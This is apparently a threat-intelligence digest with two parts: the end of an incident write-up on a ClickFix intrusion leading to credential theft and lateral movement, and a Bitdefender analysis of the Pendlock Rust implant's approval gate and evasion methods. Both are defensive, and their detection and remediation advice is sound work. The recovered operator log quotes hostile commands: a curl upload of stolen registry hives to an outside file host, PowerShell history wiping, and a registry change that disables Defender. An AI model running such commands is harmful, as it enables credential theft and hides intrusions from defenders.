+The operator then launched a windowless Python client that identified itself with a UUID, presented a certificate (consistent with certificate pinning), and connected to a server on port 443. This gave them a second access path, so killing the bin.exe implant alone would not have evicted them. We'll return to this tool in part two; however, it matches a tool that tunnels traffic over WebSocket over TLS. A tool of this kind lets an operator reach internal hosts through the victim while blending in with ordinary encrypted web traffic. That helps it pass through environments that allow outbound HTTPS and evade some network controls.
+
+Next, the operator ran ipconfig /all, which returned the workstation's IP address, subnet, default gateway, DNS servers and DNS suffix. They then ran nslookup 1, which provides the name and address of the DNS server the host is using. On a domain-joined network, that is usually the domain controller. Combined with the nltest /dclist: output from earlier, the operator now knew where the domain controllers were and the address range the workstation sat in. With the Python tunnel already in place and an offline copy of the SYSTEM hives, they now had what they needed to move on to the next host.
+
+Figure 11: Elevated/persistent bin.exe identifying targets for lateral movement
+
+Lateral movement and Service Accounts
+
+Up to this point, everything happened on the user's workstation. However, nine minutes after obtaining the registry hives, the threat actor targeted a second system: a server on the same subnet.
+
+The first thing the server saw was a successful network logon originating from the workstation's IP address, using the server's own built-in local Administrator account.
+
+The authentication used NTLM instead of Kerberos, and there were no preceding failed attempts. This is consistent with a stolen hash being replayed (rather than a password being guessed), although the logon alone cannot rule out use of the correct plaintext password. The workstation's previously stolen SAM hive (paired with the SYSTEM hive) is a likely source of this activity. This explanation requires the two machines to share the same local Administrator password.
+
+Although the traffic came from the workstation's IP, the attacker's tools did not run on the workstation; it was simply used to proxy into the network. Later in the session, the operator's own machine name was leaked through the server's logon events, even though the source IP was still the workstation's. The operator was working from their own machine and tunnelling through the python implant they had placed on the compromised workstation.
+
+With local admin access on the server already in hand, the operator tried for more. Within the span of a few seconds, they attempted to use three domain accounts to gain access: the domain Administrator and two of the managed service provider's own service accounts. Luckily, all three failed.
+
+Denied at the domain level, the threat actor used what worked. Impacket's smbexec began polling from the local Administrator account with a redirected output file, \\127.0.0.1\ADMIN$\__<numbers>. This happened 129 times in half-second intervals. Defender flagged this as VirTool:Win32/Impacket.D and removed it 18 seconds later (this was the first time Defender flagged anything during this attack). The polling carried on for another 42 seconds regardless. The operator then switched to an interactive Windows Remote Management (WinRM) session as the same local Administrator, before establishing an interactive RDP desktop session.
+
+Figure 12: Enumeration via WinRM
+
+The Operator's Session, Broken Down
+
+The legacy Windows PowerShell event log, EID 800, captured 357 records of the operator's WinRM session, allowing us to recover the WinRM session almost in full. Script Block Logging was not enabled, but the old channel caught it anyway.
+
+22:44:49 quser #Is anyone else active? 22:44:58 ping -n 1 externalfavicons.online #45.86.231.4 22:45:08 exit 22:45:44 [client upload] -> C:\Users\Public\1.ps1 22:46:17 C:/Users/Public/1.ps1 SUCCESS: The scheduled task "VeritasAltaRecoveryVault" has successfully been created. 22:46:30 [Microsoft.PowerShell.PSConsoleReadLine]::ClearHistory() ; Clear-History ; Remove-Item (Get-PSReadlineOption).HistorySavePath -Force 22:46:42 del C:/Users/Public/1.ps1 ; dir C:/Users/Public 22:46:44 [history wipe, repeated] 22:46:47 exit 22:49:19 [client upload] -> C:\Users\Public\0.ps1 22:49:25 C:/Users/Public/0.ps1 #RegSaveKey dump of SAM/SYSTEM/SECURITY 22:50:06 Compress-Archive ... ; cmd /c curl -T ; C:\Users\Public\123.zip https://qurl.sh -k ; del ...123.zip ; del ...*.hive # stray ';' -- upload never runs, zip opened via Explorer, hives deleted 22:50:37 C:/Users/Public/0.ps1 #hives dumped again) 22:50:48 Compress-Archive -Path "C:\Users\Public\*.hive" -DestinationPath "C:\Users\Public\123.zip" 22:50:56 cmd /c curl -T ; C:\Users\Public\123.zip https://qurl.sh -k #same typo) 22:51:31 cmd /c curl -T C:\Users\Public\123.zip https://qurl.sh -k #Success - uploaded 123.zip (3.8 MB)) 22:51:44 del C:\Users\Public\123.zip ; del C:\Users\Public\*.hive ; dir ... 22:51:58 del C:\Users\Public\0.ps1 ; dir C:\Users\Public 22:52:06 [history wipe, third time in this session] 22:52:08 exit
+
+A few things stood out. The hive dump performed here appears to be the same technique observed earlier, so it's likely the attacker was still trying to obtain credentials from the newly compromised host.
+
+Looking into their hive dumping script, it includes a compiled C# RegSaveKey P/Invoke using SeBackupPrivilege. This shows why reg save and file-access auditing events didn't exist when we looked earlier: the dump never touched a command-line tool.
+
+A repeated (get-location).path after each command indicates this is via a tooling wrapper rather than a raw shell. On the server, the exfiltration took three attempts. In the first two, a stray semicolon cut the curl command short, and on the second, PowerShell treated the archive path as its own command and opened the zip in Explorer. The third attempt succeeded. This points to a human operator typing these commands by hand.
+
+The threat actor cleared PSReadLine history four separate times on the server, although we were able to read the Windows PowerShell event log. Funnily enough, they never ran the cleanup on the workstation, so the entire PowerShell command sat in plaintext in the user's PSReadLine file; social-engineering banners, fake Cloudflare IDs, and all.
+
+Finally, the exfiltration upload also handed us a live lead (redacted). In it, the curl stdout was captured verbatim:
+
+✓ Success - uploaded 123.zip (3.8 MB) Expires in 1 day or after 1 download, whichever comes first You can download your file at https://qurl[.]sh/a1da512073XXXXXX/123.zip
+
+123.zip contains the three server hives. The 1 download clause is also an interesting advertised expiry in this incident.
+
+The operator's final action before the attack was contained was to disable Defender at the keyboard:
+
+reg add "HKLM\SOFTWARE\Policies\Microsoft\Windows Defender" /v DisableAntiSpyware /t REG_DWORD /d 1 /f
+
+Hidden backup-vendor folders, hourly SYSTEM persistence, domain-admin and trust enumeration, credential theft, and Defender tampering are all standard staging profiles that often precede ransomware.
+
+Part two will show that this toolkit is the documented pre-ransomware tradecraft, although the intrusion was contained before the actor could reach the next stage of the attack.
+
+Mitigation Guidance and Remediations
+
+Catch the paste before it becomes a foothold
+
+For the love of all things holy, please train your users to spot ClickFix and social engineering attempts before they become a much larger issue. In addition to this:
+
+Alert on any instances of headless conhost (conhost.exe --headless) launching PowerShell with a download cradle (iwr/Invoke-WebRequest). This fires regardless of whether the user was steered into wt.exe, explorer.exe or the Run dialog box, so it survives ClickFix parent-process variations.
+
+Hunt PSReadLine history org-wide for the following lure strings. These are template constants. In contrast, per-session values like the folder name 251, the Run-key name snowflake, and the fake Cloudflare ID are not useful indicators because they are regenerated for each victim.
+
+I am not a robot - Cloudflare ID:
+
+get_verify?i=
+
+debug_info?i=
+
+&runned=
+
+Consider restricting or blocking wt.exe for standard users via AppLocker or WDAC.
+
+Shut the persistence down
+
+Generate an alert when attrib +h +s is applied to a folder in C:\ProgramData\ or a user profile root.
+
+Treat hive theft as full local-credential compromise
+
+With SAM plus SYSTEM, the attacker holds every local NTLM hash on the host, and those hashes can be used in pass-the-hash attacks. Reset every local account on the affected host, or rebuild it, and reset any account across the environment that shares a password with that host's local admin.
+
+SECURITY exposes LSA secrets, which can include cleartext passwords for accounts configured on the host, the machine account secret, and cached domain credentials. Reset all service accounts configured on the host, rotate its machine account password, and reset the passwords of any domain users who logged on to it. Cached domain credentials can't be used for pass-the-hash, but they can be cracked offline.
+
+Conclusion
+
+None of the individual moves here is novel. ClickFix, DLL sideloading, hive theft, pass-the-hash, and Impacket are all well documented. One aspect of this attack that stood out was the timeframe: roughly two hours passed between the pasted command to the stolen server credentials, lateral movement, and multiple layers of persistence.
+
+The malware itself deserves a closer look than an incident write-up can give it. The binary the victim ran was a real, signed commercial product. The payload was hidden within what appears to be a text file of ordinary English words, while the C2 channel was disguised as a stream of valid bitmap images.
+
+But all that is a story for part two, which will be released on December 16.
+
+Indicators of Compromise (IOCs)
+
+Network / Infrastructure
+
+Item
+
+Description
+
+cloudredirect[.]online
+
+ClickFix delivery panel. URI shape /get_verify?i=<id>&a=<AD domain>&b=<join status>.
+
+forest-pet[.]com
+
+Second C2 channel (TLS/443, certificate-pinned, per-victim UUID).
+
+qurl[.]sh
+
+Exfiltration endpoint. Expires uploads after one day or one download.
+
+Disk and Memory Artifacts
+
+Item
+
+Description
+
+bin.exe
+
+SHA256: 2e9bc1f375a9ef303c034cb02b3c0365c8099c363c5369c1e5604afa3f74735e
+
+Loader host (all three copies, both hosts). A clean, signed commercial binary.
+
+Registry Key: HKCU\Software\Microsoft\Windows\CurrentVersion\Run value = snowflake
+
+Persistence mechanism.
+
+Path: C:\ProgramData\{ArcserveUDP, VeritasAltaRecoveryVault, CommvaultCompleteBackup, AzureRecoveryServices}\
+
+Hidden (+h +s) backup-vendor-themed staging directories, ArcserveUDP with an hourly SYSTEM task.
+
+File Path: hidden 3-digit folder in the profile root (e.g. 251\)
+
+Per-session extraction folder for the toolkit.
+
+File Path: C:\Users\Public\python\{python.exe, pythonw.exe, client.py, cert.pem}
+
+Staged Python interpreter and second C2 client.
+
+These IOCs are shared with detection-relevant context. The loader internals, the C2 channel and the full campaign infrastructure will be covered in part two.
+
+### [Pendlock: A Rust Implant That Only Unlocks for Its Victim](https://businessinsights.bitdefender.com/pendlock-rust-implant-malware-research)
+2026-12-15 · Bitdefender Business Insights · Bitdefender
+Evidence: first-party · single source · full text
+
+> TL;DR: Pendlock, which we found in two intrusions, is a two-part Rust implant that opens only for a victim the operator has approved
+
+TL;DR: Pendlock, which we found in two intrusions, is a two-part Rust implant that opens only for a victim the operator has approved. The stager fingerprints the host and waits as the server holds it in “pending,” and only on approval does it receive the main implant. That implant arrives re-encrypted with a fresh key and locked to the computer name the stager reported, so a copy taken anywhere else exits immediately. The gate keeps sandboxes out, and each download is unique, which defeats hash-based detection. We still obtained the implant from the live server, working from a controlled environment. Because every copy differs, defenders are better off blocking what Pendlock does than looking for what it is.
+
+Why Pendlock Matters
+
+Most malware executes the moment it is delivered. Pendlock waits for the operator to decide, host by host, whether it runs at all. We found it in two intrusions, one in the United Kingdom and one in Italy. No two copies are the same, and when its keying is on, a copy lifted off the victim’s machine does nothing anywhere else. We got the payload anyway, by retrieving it from the attacker’s own server under controlled conditions.
+
+That design is what makes Pendlock worth reporting. Much of the industry’s defenses rest on two habits: detonating a suspicious file in a sandbox to see what it does, and sharing file hashes so that what one victim sees protects the next. Pendlock is built against both. A sandbox keeps getting “pending”, and a hash from one victim will never match the file delivered to the next.
+
+Bitdefender Labs found Pendlock in October 2026 while investigating an intrusion at an organization in the United Kingdom. Endpoint protection detected and blocked the loader on every attempt, so the implant never ran there, and we recovered it directly from the attacker’s live command-and-control (C2) server, the infrastructure an attacker uses to send instructions to compromised machines. The same code and infrastructure led us to an earlier victim in Italy, where the implants did run. They also led us to the toolkit’s older C++ version and to a Linux sibling, both run from the same back end.
+
+Other researchers have reported the same toolkit in attacks across Asia, Africa and Europe, so it is not a European campaign. Its reported victims even include organizations in Russia and, on the group’s leak site, Ukraine, which suggests an operator that goes where the opportunity is. We do not know how the attacker got in. The toolkit has been publicly attributed to a ransomware group, and the Attribution section explains how far our own evidence goes.
+
+We retrieved and analyzed in detail the Rust rewrite of OpsAgent, a remote access trojan originally written in C++. We named it Pendlock because the rewrite adds multistage deployment, defenses against analysis, and a lock that ties the payload to one specific victim. The name covers both parts: the Pendlock stager, which registers the host and waits for approval, and the Pendlock implant, the full-featured backdoor it receives.
+
+Pendlock puts three checks between the operator and the implant, and one property that makes every copy different:
+
+Lock 1, in the loader: the payload decrypts only on a machine in the victim’s Active Directory domain, so a stolen copy does nothing anywhere else.
+
+The approval gate, on the server: a new host waits in “pending” until the operator approves it, so a sandbox never receives the implant.
+
+Lock 2, in the implant: it runs only on the computer whose name was reported when it was built, and exits on any other machine.
+
+A unique copy, not a lock: every download is re-encrypted with a fresh key, so file hashes never match.
+
+Figure 1. How Pendlock decides who gets the implant: a loader that opens only in the victim’s domain, an operator approval gate, and an implant that runs only on the computer it was built for.
+
+How to read this article. This article has two layers. The main body is written for security practitioners and IT leaders: how Pendlock decides who gets the implant, why that breaks common defenses, and what to do about it. The appendix is for malware analysts and threat researchers: the build-by-build loader analysis, configuration layouts and protocol details, the Italian deployment, OpsAgent and Orion, the evidence behind our attribution assessment and the host artefacts for hunting. You can stop at the recommendations without losing the argument.
+
+Where We Found It
+
+We know of two victims: one organization in the United Kingdom and one in Italy. We give no sector or other details about either. The UK material is our own investigation. Everything about Italy, OpsAgent and Orion comes from samples submitted by a third party.
+
+United Kingdom, October 2026. A Windows service ran a command to start an executable, kcinst.exe. From our analysis of the loader, that executable is meant to side-load a small DLL called KcInst32.dll. Side-loading means placing a malicious DLL where a legitimate program will load it in place of the expected library. The DLL is built to decrypt the Pendlock stager from a disguised file and run it inside a hidden, suspended msiexec.exe process (a legitimate Windows installer component, used here only to host the code). Endpoint protection detected and blocked the attempt, so we reconstructed these later steps from the loader and the payload we recovered. We did not observe them. Within half an hour the operator came back with a second build of the loader, and nine days later with a third. Every build was blocked, so no copy of the final payload ever reached the host.
+
+Italy, September 2026. About a month earlier, Pendlock was running at an organization in Italy. We had no access to that environment. Our evidence is memory dumps from two machines, one of them a server, and several implant files, all submitted by a third party to VirusTotal, the public malware-scanning service. The dumps show the implants running and checking in with their C2 from inside wsmprovhost.exe, the Windows Remote Management plugin host. Windows normally starts that process with an -Embedding switch. In both dumps, it ran without one, which we read as a launcher creating the process only to inject into it.
+
+The suspected entry point. In the UK, the commands that launched the chain came from another internal system running AhsayCBS (Ahsay Cloud Backup Suite), a backup product. Backup systems are attractive targets: they are often reachable from the internet, run with high privileges, and hold credentials for, or agents on, many other machines. AhsayCBS has had publicly disclosed vulnerabilities, among them CVE-2026-105133 and CVE-2026-105134 (Bitdefender advisory, October 2026). The vendor released hotfixes for them on 12 October, the day before the first loader drop. That is consistent with a window of exposure, nothing more. We suspect, but could not confirm, that this system was the entry point, and we have no evidence that the vendor or its product was otherwise involved in this activity. “Limits and Attribution” covers the limits of that suspicion.
+
+The Approval Gate: Fingerprint, Wait, Receive
+
+Pendlock arrives in two parts. The first, the Pendlock stager, is a Rust program of about 200 KB. It has one job: register the host with the C2 and, if the operator allows it, load the implant into memory. It is never written to disk in readable form. In the UK it was delivered inside the loader’s disguised file, which decrypts to shellcode (position-independent code that loads a program entirely in memory).
+
+Registration. On start, the stager collects a handful of host details: the computer’s name, its Active Directory (AD, Microsoft’s directory service for Windows networks) domain name, the ID and image name of the process hosting the stager and, in the UK build, the network adapter’s MAC address (its hardware address). It encrypts them and posts them to the C2 dressed as a cloud SDK initialization request, using a User-Agent (the label a program sends to identify itself) of WorkspaceCloud-SDK/4.2.1. The C2 sits behind an Amazon CloudFront address (CloudFront is a content delivery network).
+
+The server’s reply decides what happens next.
+
+Server reply
+
+What the stager does
+
+“pending”
+
+Waits roughly 15 to 25 seconds, then asks again
+
+“denied”
+
+Exits
+
+A large encrypted reply
+
+Decrypts it, checks that it is a valid Windows program, maps it into memory without writing a file, wipes its headers and runs it
+
+An error or anything else
+
+Waits and retries; after three consecutive failures it looks up the C2 address again
+
+The payload branch is reflective loading: the stager maps a DLL into its own memory without the Windows loader and without writing a file. Appendix B has the exact timings, sizes and encryption.
+
+A new host sits in “pending” until the operator releases a payload. This defeats sandbox replay in two ways. A sandbox that runs the stager will most likely see only an endless pending loop, or a “denied”. And even if the back end did release a payload, it would be built for the fingerprint the sandbox sent, keyed to the sandbox’s computer name, and would reveal nothing about the real victim. Figure 1 shows where the gate sits among the locks.
+
+How We Retrieved the Implant From the Live C2
+
+On 23 October, the day after the third build was blocked, we recovered the implant ourselves from the operator’s C2 at d26sgldutjtny4[.]cloudfront[.]net, working from a controlled environment. Our researcher wrote a small script that sent registration requests to the live C2 in the format the stager uses. [This was done with the affected organization’s knowledge and in line with Bitdefender’s internal procedures for interacting with attacker infrastructure; no data from the victim’s systems was sent beyond what was needed to obtain the payload.] The C2 held each request in “pending” first. We made two retrievals, half an hour apart. On the first, the implant arrived roughly three minutes or more after the request; on the second, the wait was longer. A delay of that size is consistent with a person approving each request rather than with an automated rule. That is an inference from two retrievals, and an automated delay, or a periodic review we could not see, is not excluded. The C2 released the implant to requests made by our script from outside the victim’s network, so whoever, or whatever, approved them apparently did not check where the requests came from.
+
+Two Locks and a Unique Copy
+
+The approval gate is the server’s decision. Around it the operator added two locks that bind the payload to its target, and one property that makes every copy different.
+
+Lock 1: the loader is keyed to the victim’s domain. Environmental keying means a payload decrypts only when a property of the machine matches a value the attacker chose in advance. The UK loader (build 3) reads the machine’s AD DNS domain name and uses it, through a hash, as key material for the payload. If the domain does not match, the loader quietly does nothing. Because the domain name is not stored in the loader, a copy taken outside the victim’s domain cannot be decrypted, and building it required the victim’s internal domain name, which shows the operator prepared for this target. The lock binds the payload to the organization, not to a single machine.
+
+Lock 2: the implant is bound to one computer. The server builds the implant for the host that asked, and seals a hash of that host’s computer name inside the implant’s encrypted configuration. The key that opens the configuration travels in the same file, so the implant can open it without contacting the server. After opening it, the implant hashes the name of the computer it is running on and compares the result with the sealed value. On a mismatch it exits before any evasion or network code runs. The UK implant (version 2.5.3) uses the computer name that the requesting stager reported, so a copy delivered to the victim’s system is bound to that system’s own name. Environmental keying is the one feature that version 2.5.3 adds over 2.5.2. The Italian implants we analyzed (version 2.5.2) had no keying, and one version 2.5.3 build served from the Italian C2 had it turned off.
+
+Every download is different, but this is not a lock. We retrieved the implant twice, half an hour apart. The two files are identical except for the encrypted configuration block and the key that unlocks it. The C2 re-encrypts the configuration with a fresh random key every time it serves the implant, so no two downloads share a file hash. Because that key travels in the same file, it does not stop anyone from running a copy. What it defeats is hash-based detection and the sharing of hashes between victims.
+
+Taken together, every implant file is unique, and when keying is on, each one runs only on the host that asked for it.
+
+What the Implant Does and How It Hides
+
+The implant is a 515 KB Rust DLL compiled on 2026-09-20. It reports version 2.5.3. The name “c2-framework” appears in its key-derivation salt and is most likely the developer’s project name; the DLL and its debug file are named “implant”. Its source paths and English-only messages point to a structured, maintained project, and its command set resembles those of commercial adversary-simulation frameworks such as Cobalt Strike, a tool red teams use to imitate attackers, a resemblance we weigh in “Limits and Attribution”.
+
+What it can do. The implant handles 40 command IDs. They cover running commands and interactive shells; listing, uploading and downloading files; listing processes and injecting code into sacrificial processes (legitimate programs started only to host injected code); running .NET programs and Windows executables entirely in memory; creating and stealing Windows access tokens and a getsystem routine that reaches SYSTEM by briefly creating a Windows service that runs a batch file from C:\Users\Public; pass-the-hash (authenticating with a stolen password hash) through a copy of the Mimikatz credential-theft tool supplied with the command; and peer-to-peer links, so a machine without internet access can be controlled through one that has it. Screenshots, keylogging and clipboard capture work through helper shellcode that the C2 sends, so those capabilities do not appear in static analysis of the implant alone.
+
+How it talks. The implant keeps up the same disguise as the stager: JSON requests that look like a cloud SDK, fake telemetry traffic and a CloudFront address. It sends them through its own statically linked TLS client instead of the standard Windows web and TLS libraries, so security tools that hook (modify) those libraries (WinHTTP, WinINet and SChannel) to watch traffic see only raw TCP connections to port 443. Inside the TLS layer, messages are encrypted again, through the Windows cryptography library (bcrypt.dll), with a key derived from a pre-shared key (PSK, a secret built into both the malware and the server). The PSK was the same in every build we recovered, which is how we read check-ins found in memory dumps. We are not publishing its value.
+
+How it hides. Three techniques target the telemetry that security tools depend on. It blinds ETW (Event Tracing for Windows, the logging framework many security tools read) by setting a hardware breakpoint on the function that emits the events, so events are dropped without modifying any code. The breakpoint covers only the implant’s main thread. It makes Windows kernel calls through instructions inside ntdll (the core Windows system library) so the calls look legitimate and avoid security-tool hooks. And it builds synthetic call-stack frames so that sensitive calls appear to come from a normal thread. The stager loads the implant reflectively and wipes its headers, so no implant file exists on disk. The implant installs no autostart persistence of its own, which means it depends on whatever launched it. Appendix C has the mechanics.
+
+Part of a Larger Toolkit
+
+Pendlock is the Rust successor of OpsAgent, a C++ Windows remote access trojan (RAT, malware that gives an attacker interactive control of a machine). It keeps most of the command set and the same transport choices (its own TLS library over raw sockets, WebSocket, CloudFront fronting, fake telemetry), but uses a new message protocol and new encryption. The same GitHub page holds records for both, and one C2 address, 157[.]20[.]104[.]111, was published for both. Kaspersky has reported OpsAgent in ransomware attacks (Kaspersky research, November 2026). Its report does not cover the approval gate or the two locks that tie the implant to its victim. The same back end also runs a Go-based Linux RAT called “Orion”. We know OpsAgent and Orion only from submitted samples, and we have no record of either running on a victim of our own.
+
+All three implants have encrypted C2 records on one shared GitHub repository used as a dead-drop: a public web page where an attacker posts encrypted C2 addresses, so malware can find its servers without hard-coding them. The page is hxxps://github[.]com/RonaldCMalcolm1983/staticPage. Each has its own pair of marker strings that bracket its records, and its own key, so each reads only its own records, and the operator has updated the records since January 2026. The repository was taken down on 13 November 2026 at the request of Bitdefender Labs. The C++ OpsAgent cannot find its C2 without the page. The shared page and the shared addresses are why we treat the three as linked.
+
+The account behind the repository was dormant for five years before its 2026 activity, which suggests, but does not prove, that it was taken over. Appendix F has the history and why attackers favor old accounts.
+
+External research identified the operator’s C2 login panel at 45[.]76[.]191[.]94 on TCP 443 over HTTPS. We analyzed the address and its login page is titled “GANK”. We could not independently verify that the panel belongs to this operator.
+
+Figure 2. Three implants run from one back end: all have encrypted C2 records on the same GitHub page, and their server lists overlap
+
+Limits and Attribution
+
+We do not know how the attacker first got in. The remote commands came from an internal AhsayCBS system, and we suspect a vulnerability in it was exploited, but we could not confirm that. We found no evidence that the implant ran on the UK host, and we have no record of OpsAgent or Orion running on any victim of ours. We also had no access to the Italian environment. Appendix H lists what we could not examine.
+
+Attribution. We judged from the start that this was most likely a financially motivated intrusion, but we could not rule out the alternative that it was an offensive security exercise, a red-team or penetration-testing engagement. The command set, the product-like naming and the scope controls all fit that reading, and the few language and location artefacts point in different directions. Published research explains why. Kaspersky attributes OpsAgent to a ransomware and extortion group it calls AuditTeam, which demands an “Audit & Consulting fee” in exchange for a vulnerability report: in effect an unrequested penetration test, with the fee as the euphemism for extortion (Kaspersky research, November 2026). That framing accounts for the signs we normally associate with red teams. A victim in Russia sits oddly with the Chinese-language messages in one of the toolkit’s test programs, which is more consistent with a financially motivated operator, though we treat this as weak evidence.
+
+We saw no ransomware or ransom note on either of our victims, and we have not verified Kaspersky’s attribution, but our infrastructure findings show that Pendlock belongs to the same toolkit. On balance, we judge a financially motivated intrusion much more likely than an engagement, and we do not attribute it to any country. Anyone who recognizes this tooling from an engagement can contact us at decode@bitdefender.com so it can be deconflicted. Appendix H holds the evidence.
+
+Conclusion and Recommendations
+
+What first looked like a single blocked side-loading attempt on one UK system turned out to be the visible edge of a larger operation. The operator came prepared with a loader keyed to the victim’s own domain and a service-driven launch from another internal host. Behind that sat a C2 that releases payloads only to hosts it approves, re-keys every download and locks the implant to one machine. When the loader was blocked, the operator rebuilt it and tried again, three builds in nine days. Bitdefender GravityZone detected and blocked the loader on every attempt, and we found no evidence the implant ran on the UK host.
+
+Gated, re-keyed, host-locked delivery is aimed squarely at the way much of the industry still shares and consumes threat intelligence. A file hash from one victim will never match the next, and a sandbox will never get past “pending”. What the operator cannot vary from victim to victim is behavior. A process still has to be created to host the code, the C++ version still has to fetch its dead-drop page, and the traffic still has to reach a C2, which in the samples we have always sits behind a CloudFront name. Detection built on those behaviors does not depend on who the operator is or which file they send.
+
+Block sacrificial-process behavior, not files. Both deployments were built to host the injected code in a freshly created system process: msiexec.exe in the UK and wsmprovhost.exe in Italy. In Italy that process then talked to CloudFront. In the UK, endpoint protection blocked the chain before the injection, so no connection was made. Runtime behavioral monitoring can catch this regardless of the payload hash. It should flag newly created system processes that are suspended or started without their usual switches, and then make outbound connections. The tradeoff is tuning: msiexec.exe makes legitimate connections during installs, so baseline your software deployment tooling first.
+
+Alert on short-lived services that run batch files from C:\Users\Public. The getsystem design in both Pendlock and OpsAgent creates a service, runs a .bat from C:\Users\Public (or its Documents subfolder) and deletes the service within seconds. Legitimate software rarely installs services that point at cmd.exe and a batch file in a world-writable folder, so a rule on service creation (Event ID 7045) with that binary path should catch both implants.
+
+Treat unexplained GitHub and CloudFront traffic from servers as a signal, and block by host name. The C++ OpsAgent cannot connect at all without fetching its dead-drop page, and every Windows C2 configured in the samples we recovered sits behind a *.cloudfront.net name, though the dead-drop has also published bare IP addresses, so do not rely on the CloudFront pattern alone. The page has since been taken down at our request and the latest Rust builds no longer use it, so the GitHub signal now mainly helps when hunting back through logs.
+
+Servers rarely need to read arbitrary GitHub pages. Restricting server egress to known destinations, and blocking the C2 host names listed in the public IOC repository at the DNS or proxy layer, works where IP blocking cannot, because CloudFront edge addresses are shared with legitimate sites.
+
+Retain network captures and process memory. Every Pendlock build we have uses the same static PSK, which is how we read check-ins recovered from memory. If the outer TLS layer can be removed, inner-layer decryption of captured traffic is possible in principle, though we have not tested it, so treat it as an investigative option rather than a control to rely on. The practical step is retention: process memory and full packet capture from suspected hosts are what turn a static key into evidence.
+
+Give backup infrastructure the same patching and monitoring as the systems it protects. We could not confirm how the attacker got in, but the UK chain was launched from a backup server with administrative reach across the network. Systems like that hold credentials or agents on many other machines. Patch them promptly, restrict their management interfaces to administrator networks, and monitor them for remote command execution as closely as domain controllers.
+
+IOCs and How to Follow Our Research
+
+Bitdefender IntelliZone gives customers access to our threat intelligence, including the indicators and context from this research (IntelliZone portal). The indicators for this research are published as a snapshot in the Bitdefender public GitHub IOC repository: Pendlock indicators.
+
+To follow our research, subscribe to the Ctrl-Alt-DECODE newsletter. And join our live discussion of Pendlock:
+
+Internal addresses, host names and victim identifiers are withheld.
+
+Appendix: Technical Detail for Researchers and Analysts
+
+This appendix is for malware analysts and threat researchers. Nothing here is needed to follow the argument above. File hashes, build identifiers and dead-drop marker strings are in the public IOC repository, not in this article. Domains and addresses appear below only where the analysis needs them.
+
+Appendix A: The UK Intrusion and the KcInst32.dll Loader
+
+The KcInst32.dll Attack Chain: One Launcher, Three Loaders, One Recovered Container
+
+Our investigation found three bursts of activity on the affected system. Times are UTC, from detection telemetry:
+
+Detection time (UTC)
+
+Event
+
+2026-10-13 11:55
+
+KcInst32.dll build 1 written to C:\Users\Public\kcinst32.dll
+
+2026-10-13 11:57
+
+A service runs cmd.exe /c start C:\Users\Public\kcinst.exe as SYSTEM. Detected and blocked
+
+2026-10-13 12:21
+
+KcInst32.dll replaced by build 2; chain relaunched. Detected and blocked
+
+2026-10-22 16:23:51
+
+KcInst32.dll replaced by build 3
+
+2026-10-22 16:23:52
+
+A fresh unknown.ico written next to it
+
+2026-10-22 16:24
+
+Chain relaunched. Detected and blocked; further detections until 2026-10-23 19:31
+
+Each launch followed the same recorded process chain: services.exe started cmd.exe as SYSTEM, which ran cmd.exe /c start C:\Users\Public\kcinst.exe. A Windows service was the operator’s means of execution, and every relaunch came the same way, through the Windows command shell. That is where the recorded chain ends. The rest is reconstructed from the loader builds we collected and the payload container we recovered, because endpoint protection blocked every attempt. In that reconstruction, kcinst.exe loads KcInst32.dll from the same folder. The DLL is built to read and decrypt the companion file unknown.ico, which holds Donut shellcode (position-independent code generated by the open-source Donut tool to load a program entirely in memory). That shellcode would unpack the Pendlock stager, which would then contact the C2. The ATT&CK technique for each step is listed in Appendix J.
+
+There is one launcher executable, three loader DLL builds, and one recovered payload container:
+
+kcinst.exe, the launcher started by the service. Not recovered.
+
+KcInst32.dll, the loader. Three builds were seen on the system. We collected builds 2 and 3; build 1 was not collected, so its keying is unknown.
+
+unknown.ico, the encrypted payload container. Both collected loaders are built to read a file with this name. We recovered one container, the one delivered with build 3 on 22 October. The container that went with build 2 was not recovered, and we do not know whether build 1 had one. There may have been two or three distinct containers in total.
+
+The decrypted shellcode, the stager and everything after it in this article come from the build 3 container.
+
+Endpoint protection detected and blocked the chain at every attempt. We found no evidence the stager ever reached its C2 from the UK host, and no evidence the implant ever ran there.
+
+kcinst.exe matches the name in the loader’s export table, so it is very likely a legitimate installer component that the operator brought along as a side-loading host. We could not identify its vendor. The loader exports a single function, KcPostInstall, which is empty. All the work happens in DllMain, the function Windows calls as soon as a DLL is loaded, so the host executable only needs to import that name. To look harmless on disk, the loader carries fake Microsoft version information: builds present themselves as ctfmon.dll (10.0.19794.514) or sihost.dll (10.0.22675.736).
+
+Figure 3. The UK attack chain: the service launch was recorded; the later steps are reconstructed from analysis of the loader and recovered payload, because endpoint protection blocked every attempt.
+
+Suspected AhsayCBS Entry Point
+
+This remains a hypothesis, and the main text gives the reasoning and its limits.
+
+Defender action: Alert when services.exe spawns cmd.exe with /c start pointing to an executable in C:\Users\Public, and correlate the service creation (System log Event ID 7045) with remote management connections from backup or other infrastructure servers.
+
+Three KcInst32.dll Builds in Nine Days
+
+The three builds share one design. The loader is small (18,944 bytes) and written to stay quiet:
+
+Hashed API resolution. It finds Windows functions by comparing case-insensitive DJB2 hashes (a simple, fast string-hashing algorithm) of their names, XORed with a different key in each build (0x3CE344FF, 0x3D9E1069), so the names of the functions it actually uses do not appear in the file. XOR is a bitwise operation that, combined with a key, serves as simple encryption.
+
+Encoded strings. Strings are decoded as enc ^ key4[i & 3] ^ key32[i & 31]. They decode to only two values: the payload name unknown.ico and the injection target C:\Windows\System32\msiexec.exe.
+
+Delayed start. Once its keying check passes, the loader waits about three seconds before reading its payload.
+
+Clean-up. After reading unknown.ico into memory, it deletes the file.
+
+Injection into a sacrificial process. A sacrificial process is a legitimate program started only to host injected code. The loader creates a hidden, suspended msiexec.exe, maps the decrypted shellcode into it through a shared memory section, and runs it by queuing an APC (asynchronous procedure call, a Windows mechanism that makes a thread run a given function) to the suspended main thread.
+
+What changed between builds is the file hash and the keying:
+
+Build
+
+Seen (UTC)
+
+Keyed to
+
+Collected
+
+1
+
+2026-10-13 11:55
+
+unknown
+
+no
+
+2
+
+2026-10-13 12:21
+
+host executable name kcinst.exe
+
+yes
+
+3
+
+2026-10-22 16:23
+
+the victim’s Active Directory domain name
+
+yes
+
+File hashes for the collected files are in the public IOC repository.
+
+The sequence is two attempts within half an hour on 13 October, both blocked, then a nine-day pause, then a third build bound to the victim’s own domain and delivered with a fresh encrypted payload. Every new build changed the file hash, and build 3 also changed what the loader was keyed to.
+
+Figure 4. Three loader builds in nine days: two blocked on 13 October, then a third bound to the victim’s domain on 22 October, also blocked
+
+KcInst32.dll Keying: Locked to the Victim’s Domain
+
